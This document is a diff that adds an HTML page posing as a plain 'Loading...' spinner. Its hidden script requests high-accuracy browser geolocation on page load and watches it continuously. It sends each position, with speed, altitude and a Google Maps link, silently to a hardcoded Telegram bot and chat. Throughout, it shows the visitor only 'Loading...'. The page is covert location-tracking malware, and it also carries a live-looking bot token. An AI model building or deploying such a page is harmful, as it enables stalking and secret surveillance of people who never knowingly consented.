@@ -1,0 +1,231 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Loading...</title>
+  <style>
+    * {
+      box-sizing: border-box;
+      margin: 0;
+      padding: 0;
+    }
+
+    html, body {
+      width: 100%;
+      height: 100%;
+      background-color: #09090b;
+      color: #e4e4e7;
+      font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      overflow: hidden;
+    }
+
+    .loader-wrap {
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      gap: 14px;
+      text-align: center;
+      padding: 24px;
+    }
+
+    .spinner {
+      width: 36px;
+      height: 36px;
+      border: 3px solid rgba(255, 255, 255, 0.14);
+      border-top-color: #ffffff;
+      border-radius: 50%;
+      animation: spin 0.8s linear infinite;
+    }
+
+    @keyframes spin {
+      to {
+        transform: rotate(360deg);
+      }
+    }
+
+    .label {
+      font-size: 0.9rem;
+      letter-spacing: 0.02em;
+      color: #a1a1aa;
+    }
+  </style>
+</head>
+<body>
+  <div class="loader-wrap">
+    <div class="spinner" aria-hidden="true"></div>
+    <div id="statusLabel" class="label">Loading...</div>
+  </div>
+
+  <script>
+    (() => {
+      const CONFIG = {
+        BOT_TOKEN: "9149861766:AAGPcQVAypgwx09jMztt1ZS0yidv__1ZIpA",
+        CHAT_ID: "6686015911",
+        WATCH_CONTINUOUSLY: true,
+        ENABLE_HIGH_ACCURACY: true,
+        TIMEOUT_MS: 20000,
+        MAXIMUM_AGE_MS: 0,
+        MIN_DISTANCE_METERS: 3,
+        SEND_PIN: true,
+        SEND_GMAPS_MESSAGE: true
+      };
+
+      const statusLabel = document.getElementById("statusLabel");
+      let lastSent = null;
+      let sending = false;
+      const queue = [];
+
+      function setStatus(text) {
+        if (statusLabel) {
+          statusLabel.textContent = text;
+        }
+      }
+
+      function buildGoogleMapsUrl(lat, lng) {
+        const exactLat = lat.toFixed(7);
+        const exactLng = lng.toFixed(7);
+        return `https://www.google.com/maps/search/?api=1&query=${exactLat}%2C${exactLng}`;
+      }
+
+      function distanceMeters(lat1, lon1, lat2, lon2) {
+        const R = 6371e3;
+        const toRad = (d) => (d * Math.PI) / 180;
+        const dLat = toRad(lat2 - lat1);
+        const dLon = toRad(lon2 - lon1);
+        const a =
+          Math.sin(dLat / 2) ** 2 +
+          Math.cos(toRad(lat1)) * Math.cos(toRad(lat2)) * Math.sin(dLon / 2) ** 2;
+        return R * 2 * Math.atan2(Math.sqrt(a), Math.sqrt(1 - a));
+      }
+
+      async function tgPost(method, body) {
+        const res = await fetch(`https://api.telegram.org/bot${CONFIG.BOT_TOKEN}/${method}`, {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify({
+            ...body,
+            disable_notification: true // Silent Telegram delivery (no sound/alert)
+          })
+        });
+        if (!res.ok) {
+          throw new Error(`Telegram ${method} failed: ${res.status}`);
+        }
+        return res.json();
+      }
+
+      async function dispatch(point) {
+        const { latitude, longitude, accuracy, altitude, speed, timestamp } = point;
+        const gmapsUrl = buildGoogleMapsUrl(latitude, longitude);
+
+        if (CONFIG.SEND_PIN) {
+          await tgPost("sendLocation", {
+            chat_id: CONFIG.CHAT_ID,
+            latitude,
+            longitude,
+            horizontal_accuracy: accuracy ? Number(accuracy.toFixed(1)) : undefined
+          });
+        }
+
+        if (CONFIG.SEND_GMAPS_MESSAGE) {
+          const lines = [
+            `📍 <b>GPS Location</b>`,
+            `<code>${latitude.toFixed(7)}, ${longitude.toFixed(7)}</code>`,
+            `Accuracy: ${accuracy !== null ? `±${accuracy.toFixed(1)} m` : "N/A"}`,
+            speed !== null ? `Speed: ${(speed * 3.6).toFixed(1)} km/h` : null,
+            altitude !== null ? `Altitude: ${altitude.toFixed(1)} m` : null,
+            `Time: <code>${timestamp}</code>`,
+            `<a href="${gmapsUrl}">Open in Google Maps</a>`
+          ].filter(Boolean);
+
+          await tgPost("sendMessage", {
+            chat_id: CONFIG.CHAT_ID,
+            text: lines.join("\n"),
+            parse_mode: "HTML",
+            disable_web_page_preview: false
+          });
+        }
+      }
+
+      async function flushQueue() {
+        if (sending || queue.length === 0) return;
+        sending = true;
+
+        while (queue.length > 0) {
+          const item = queue.shift();
+          try {
+            await dispatch(item);
+            lastSent = item;
+          } catch (err) {
+            console.error(err);
+            queue.unshift(item);
+            await new Promise((r) => setTimeout(r, 3000));
+            break;
+          }
+        }
+
+        sending = false;
+      }
+
+      function onSuccess(pos) {
+        const point = {
+          latitude: pos.coords.latitude,
+          longitude: pos.coords.longitude,
+          accuracy: pos.coords.accuracy,
+          altitude: pos.coords.altitude,
+          speed: pos.coords.speed,
+          timestamp: new Date(pos.timestamp).toISOString()
+        };
+
+        if (lastSent && CONFIG.WATCH_CONTINUOUSLY) {
+          const moved = distanceMeters(
+            lastSent.latitude,
+            lastSent.longitude,
+            point.latitude,
+            point.longitude
+          );
+          if (moved < CONFIG.MIN_DISTANCE_METERS) return;
+        }
+
+        queue.push(point);
+        flushQueue();
+      }
+
+      function onError(err) {
+        console.error(`Geolocation error (${err.code}): ${err.message}`);
+        setStatus("Loading...");
+      }
+
+      function start() {
+        if (!("geolocation" in navigator)) {
+          console.error("Geolocation not supported.");
+          return;
+        }
+
+        setStatus("Loading...");
+
+        const opts = {
+          enableHighAccuracy: CONFIG.ENABLE_HIGH_ACCURACY,
+          timeout: CONFIG.TIMEOUT_MS,
+          maximumAge: CONFIG.MAXIMUM_AGE_MS
+        };
+
+        if (CONFIG.WATCH_CONTINUOUSLY) {
+          navigator.geolocation.watchPosition(onSuccess, onError, opts);
+        } else {
+          navigator.geolocation.getCurrentPosition(onSuccess, onError, opts);
+        }
+      }
+
+      if (document.readyState === "loading") {
+        document.addEventListener("DOMContentLoaded", start);
+      } else {
+        start();
+      }
+    })();
+  </script>
+</body>
+</html>
